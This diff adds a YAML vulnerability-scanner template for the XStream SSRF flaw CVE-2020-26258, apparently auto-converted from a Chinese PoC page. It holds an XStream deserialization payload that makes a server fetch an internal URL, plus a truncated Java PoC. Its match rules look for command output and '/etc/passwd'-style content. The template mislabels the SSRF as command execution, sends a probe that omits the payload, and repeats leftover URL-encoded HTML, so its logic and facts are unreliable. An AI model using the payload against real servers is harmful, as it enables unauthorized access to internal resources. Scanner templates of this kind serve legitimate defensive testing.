@@ -1,0 +1,143 @@
+Id:
+VulnIde: 'vuln-Tss-5158'
+Name: 'XStream-SSRF-CVE-2020-26258'
+CVEId: 'CVE-2020-26258'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/internal/:'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】XStream-SSRF-CVE-2020-26258
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EXStream-SSRF-CVE-2020-26258%3C/h1%3E
+  %3Cp%3EPoC：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E<map>
+   <entry>
+   <jdk.nashorn.internal.objects.NativeString>
+   <flags>0</flags>
+   <value class='com.sun.xml.internal.bind.v2.runtime.unmarshaller.Base64Data'>
+   <dataHandler>
+   <dataSource class='javax.activation.URLDataSource'>
+   <url>http://localhost:8080/internal/:</url>
+   </dataSource>
+   <transferFlavors/>
+   </dataHandler>
+   <dataLen>0</dataLen>
+   </value>
+   </jdk.nashorn.internal.objects.NativeString>
+   <string>test</string>
+   </entry>
+  </map>
+  XStream xstream = new XStream();
+  xstream.fromXML(xml);
+  %3C/pre%3E
+  %3Cp%3E%3Cstrong%3ECVE_2020_26258.java%3C/strong%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eimport com.thoughtworks.xstream.XStream;
+  /*
+  CVE-2020-26258: A Server-Side Forgery Request can be activated unmarshalling
+  with XStream to access data streams from an arbitrary URL referencing a resource in an intranet or the local host.
+  All versions until and including version 1.4.14
+  https://x-stream.github.io/CVE-2020-26258.html
+  Security framework of XStream not explicitly initialized, using predefined black list on your own risk.
+  */
+  public class CVE_2020_26258 {
+   public static void
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-7382）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107382
+  https://x-stream.github.io/CVE-2020-26258.html
+  https://raw.githubusercontent.com/jas502n/CVE-2020-26259/main/CVE_2020_26258.java
+  https://raw.githubusercontent.com/jas502n/CVE-2020-26259/main/CVE_2020_26258.java%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: XStream-SSRF-CVE-2020-26258
+    Description: |
+      【语料描述】XStream-SSRF-CVE-2020-26258
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EXStream-SSRF-CVE-2020-26258%3C/h1%3E
+      %3Cp%3EPoC：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<map>
+       <entry>
+       <jdk.nashorn.internal.objects.NativeString>
+       <flags>0</flags>
+       <value class='com.sun.xml.internal.bind.v2.runtime.unmarshaller.Base64Data'>
+       <dataHandler>
+       <dataSource class='javax.activation.URLDataSource'>
+       <url>http://localhost:8080/internal/:</url>
+       </dataSource>
+       <transferFlavors/>
+       </dataHandler>
+       <dataLen>0</dataLen>
+       </value>
+       </jdk.nashorn.internal.objects.NativeString>
+       <string>test</string>
+       </entry>
+      </map>
+      XStream xstream = new XStream();
+      xstream.fromXML(xml);
+      %3C/pre%3E
+      %3Cp%3E%3Cstrong%3ECVE_2020_26258.java%3C/strong%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eimport com.thoughtworks.xstream.XStream;
+      /*
+      CVE-2020-26258: A Server-Side Forgery Request can be activated unmarshalling
+      with XStream to access data streams from an arbitrary URL referencing a resource in an intranet or the local host.
+      All versions until and including version 1.4.14
+      https://x-stream.github.io/CVE-2020-26258.html
+      Security framework of XStream not explicitly initialized, using predefined black list on your own risk.
+      */
+      public class CVE_2020_26258 {
+       public static void
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-7382）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-7382)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-7382). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
